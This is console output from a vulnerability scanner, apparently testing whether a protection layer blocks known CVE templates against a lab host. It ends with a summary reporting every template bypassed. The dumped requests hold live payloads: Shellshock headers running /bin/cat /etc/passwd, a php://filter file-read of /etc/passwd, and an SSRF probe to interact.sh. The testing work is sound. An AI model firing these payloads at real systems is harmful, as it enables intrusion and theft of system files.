+[Workers: 5, PayloadThreads: 1] Processed: 48/51 (Run: 48, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m43s[Workers: 5, PayloadThreads: 1] Processed: 48/51 (Run: 48, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m43s[Workers: 5, PayloadThreads: 1] Processed: 48/51 (Run: 48, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m44s[Workers: 5, PayloadThreads: 1] Processed: 48/51 (Run: 48, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m44s[Workers: 5, PayloadThreads: 1] Processed: 48/51 (Run: 48, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m45s[Workers: 5, PayloadThreads: 1] Processed: 48/51 (Run: 48, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m45s[Workers: 5, PayloadThreads: 1] Processed: 48/51 (Run: 48, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m46s[Workers: 5, PayloadThreads: 1] Processed: 48/51 (Run: 48, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m46s[Workers: 5, PayloadThreads: 1] Processed: 48/51 (Run: 48, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m47s[Workers: 5, PayloadThreads: 1] Processed: 48/51 (Run: 48, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m47s[[34mINF[0m] [CVE-2014-9617] Dumped HTTP request for http://192.168.8.134/CVE-2014-9617/remotereporter/load_logfiles.php?server=127.0.0.1&url=https://interact.sh/
+
+GET /CVE-2014-9617/remotereporter/load_logfiles.php?server=127.0.0.1&url=https://interact.sh/ HTTP/1.1
+Host: 192.168.8.134
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.2
+Connection: close
+Accept: */*
+Accept-Language: en
+Accept-Encoding: gzip
+
+[[33mWRN[0m] [CVE-2014-9617] Could not execute request for http://192.168.8.134: cause="context deadline exceeded (Client.Timeout exceeded while awaiting headers)" chain="got err while executing http://192.168.8.134/CVE-2014-9617/remotereporter/load_logfiles.php?server=127.0.0.1&url=https://interact.sh/"
+[Workers: 5, PayloadThreads: 1] Processed: 49/51 (Run: 49, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m48s[Workers: 5, PayloadThreads: 1] Processed: 49/51 (Run: 49, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m48s[Workers: 5, PayloadThreads: 1] Processed: 49/51 (Run: 49, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m49s[Workers: 5, PayloadThreads: 1] Processed: 49/51 (Run: 49, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m49s[Workers: 5, PayloadThreads: 1] Processed: 49/51 (Run: 49, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m50s[Workers: 5, PayloadThreads: 1] Processed: 49/51 (Run: 49, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m50s[Workers: 5, PayloadThreads: 1] Processed: 49/51 (Run: 49, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m51s[Workers: 5, PayloadThreads: 1] Processed: 49/51 (Run: 49, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m51s[Workers: 5, PayloadThreads: 1] Processed: 49/51 (Run: 49, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m52s[[34mINF[0m] [CVE-2014-2383] Dumped HTTP request for http://192.168.8.134/CVE-2014-2383/wp-content/plugins/wp-ecommerce-shop-styling/includes/dompdf/dompdf.php?input_file=php://filter/resource=/etc/passwd
+
+GET /CVE-2014-2383/wp-content/plugins/wp-ecommerce-shop-styling/includes/dompdf/dompdf.php?input_file=php://filter/resource=/etc/passwd HTTP/1.1
+Host: 192.168.8.134
+User-Agent: Mozilla/5.0 (Kubuntu; Linux i686) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/141.0.0.0 Safari/537.36
+Accept: */*
+Accept-Language: en
+Accept-Encoding: gzip
+
+[[33mWRN[0m] [CVE-2014-2383] Could not execute request for http://192.168.8.134: GET http://192.168.8.134/CVE-2014-2383/PhpSpreadsheet/Writer/PDF/DomPDF.php?input_file=php://filter/resource=/etc/passwd giving up after 2 attempts: Get "http://192.168.8.134/CVE-2014-2383/PhpSpreadsheet/Writer/PDF/DomPDF.php?input_file=php://filter/resource=/etc/passwd": context deadline exceeded (Client.Timeout exceeded while awaiting headers); GET http://192.168.8.134/CVE-2014-2383/lib/dompdf/dompdf.php?input_file=php://filter/resource=/etc/passwd giving up after 2 attempts: Get "http://192.168.8.134/CVE-2014-2383/lib/dompdf/dompdf.php?input_file=php://filter/resource=/etc/passwd": context deadline exceeded (Client.Timeout exceeded while awaiting headers); GET http://192.168.8.134/CVE-2014-2383/dompdf.php?input_file=php://filter/resource=/etc/passwd giving up after 2 attempts: Get "http://192.168.8.134/CVE-2014-2383/dompdf.php?input_file=php://filter/resource=/etc/passwd": context deadline exceeded (Client.Timeout exceeded while awaiting headers)
+[[34mINF[0m] [CVE-2014-6271] Dumped HTTP request for http://192.168.8.134/CVE-2014-6271/cgi-bin/status/status.cgi
+
+GET /CVE-2014-6271/cgi-bin/status/status.cgi HTTP/1.1
+Host: 192.168.8.134
+User-Agent: Mozilla/5.0 (Kubuntu; Linux i686) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/134.0.0.0 Safari/537.36
+Accept: */*
+Accept-Language: en
+Cookie: () { ignored; }; echo Content-Type: text/html; echo ; /bin/cat /etc/passwd
+Referer: () { ignored; }; echo Content-Type: text/html; echo ; /bin/cat /etc/passwd
+Shellshock: () { ignored; }; echo Content-Type: text/html; echo ; /bin/cat /etc/passwd
+Accept-Encoding: gzip
+
+[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m52s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m53s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m53s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m54s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m54s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m55s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m55s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m56s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m56s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m57s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m57s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m58s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m58s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m59s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 1m59s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m0s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m0s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m1s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m1s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m2s[[34mINF[0m] [CVE-2014-6271] Dumped HTTP request for http://192.168.8.134/CVE-2014-6271/test.cgi
+
+GET /CVE-2014-6271/test.cgi HTTP/1.1
+Host: 192.168.8.134
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/106.0.0.0 Safari/537.36
+Accept: */*
+Accept-Language: en
+Cookie: () { ignored; }; echo Content-Type: text/html; echo ; /bin/cat /etc/passwd
+Referer: () { ignored; }; echo Content-Type: text/html; echo ; /bin/cat /etc/passwd
+Shellshock: () { ignored; }; echo Content-Type: text/html; echo ; /bin/cat /etc/passwd
+Accept-Encoding: gzip
+
+[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m2s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m3s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m3s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m4s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m4s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m5s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m5s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m6s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m6s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m7s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m7s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m8s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m8s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m9s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m9s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m10s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m10s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m11s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m11s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m12s[[34mINF[0m] [CVE-2014-6271] Dumped HTTP request for http://192.168.8.134/CVE-2014-6271/debug.cgi
+
+GET /CVE-2014-6271/debug.cgi HTTP/1.1
+Host: 192.168.8.134
+User-Agent: Mozilla/5.0 (X11; Linux i686; rv:1.9.5.20) Gecko/ Firefox/3.6.14
+Accept: */*
+Accept-Language: en
+Cookie: () { ignored; }; echo Content-Type: text/html; echo ; /bin/cat /etc/passwd
+Referer: () { ignored; }; echo Content-Type: text/html; echo ; /bin/cat /etc/passwd
+Shellshock: () { ignored; }; echo Content-Type: text/html; echo ; /bin/cat /etc/passwd
+Accept-Encoding: gzip
+
+[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m12s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m13s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m13s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m14s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m14s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m15s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m15s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m16s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m16s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m17s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m17s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m18s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m18s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m19s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m19s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m20s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m20s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m21s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m21s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m22s[[34mINF[0m] [CVE-2014-6271] Dumped HTTP request for http://192.168.8.134/CVE-2014-6271/cgi-bin/test-cgi
+
+GET /CVE-2014-6271/cgi-bin/test-cgi HTTP/1.1
+Host: 192.168.8.134
+User-Agent: Mozilla/5.0 (X11; Linux i686; rv:124.0) Gecko/20100101 Firefox/124.0
+Accept: */*
+Accept-Language: en
+Cookie: () { ignored; }; echo Content-Type: text/html; echo ; /bin/cat /etc/passwd
+Referer: () { ignored; }; echo Content-Type: text/html; echo ; /bin/cat /etc/passwd
+Shellshock: () { ignored; }; echo Content-Type: text/html; echo ; /bin/cat /etc/passwd
+Accept-Encoding: gzip
+
+[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m22s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m23s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m23s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m24s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m24s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m25s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m25s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m26s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m26s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m27s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m27s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m28s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m28s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m29s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m29s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m30s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m30s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m31s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m31s[Workers: 5, PayloadThreads: 1] Processed: 50/51 (Run: 50, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m32s[[34mINF[0m] [CVE-2014-6271] Dumped HTTP request for http://192.168.8.134/CVE-2014-6271/cgi-bin/test.cgi
+
+GET /CVE-2014-6271/cgi-bin/test.cgi HTTP/1.1
+Host: 192.168.8.134
+User-Agent: Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:138.0) Gecko/20100101 Firefox/138.0
+Accept: */*
+Accept-Language: en
+Cookie: () { ignored; }; echo Content-Type: text/html; echo ; /bin/cat /etc/passwd
+Referer: () { ignored; }; echo Content-Type: text/html; echo ; /bin/cat /etc/passwd
+Shellshock: () { ignored; }; echo Content-Type: text/html; echo ; /bin/cat /etc/passwd
+Accept-Encoding: gzip
+
+[[33mWRN[0m] [CVE-2014-6271] Could not execute request for http://192.168.8.134: GET http://192.168.8.134/CVE-2014-6271 giving up after 2 attempts: Get "http://192.168.8.134/CVE-2014-6271": context deadline exceeded (Client.Timeout exceeded while awaiting headers); GET http://192.168.8.134/CVE-2014-6271/cgi-bin/status giving up after 2 attempts: Get "http://192.168.8.134/CVE-2014-6271/cgi-bin/status": context deadline exceeded (Client.Timeout exceeded while awaiting headers); GET http://192.168.8.134/CVE-2014-6271/cgi-bin/stats giving up after 2 attempts: Get "http://192.168.8.134/CVE-2014-6271/cgi-bin/stats": context deadline exceeded (Client.Timeout exceeded while awaiting headers)
+[Workers: 5, PayloadThreads: 1] Processed: 51/51 (Run: 51, Skip/Err: 0) | Requests Fired: 29 | Speed: 0 req/s | Elapsed: 2m32s
+────────────────────────────────────────────────────────────
+Templates : 51 total  (0 skipped/err)  (38 incomplete)
+Requests  : 85 defined / 29 fired
+
+[ CVE / Template Metrics ]
+Templates (Complete)  : 13
+Coverage  (Complete)  : 0 prevented (0.0%) / 13 bypassed (100.0%)
+Templates (Incomplete): 38
+Coverage  (Incomplete): 0 prevented (0.0%) / 38 bypassed (100.0%)
+Status Codes (Complt) : 404:15
+Status Codes (Incmp)  : 404:14
+────────────────────────────────────────────────────────────
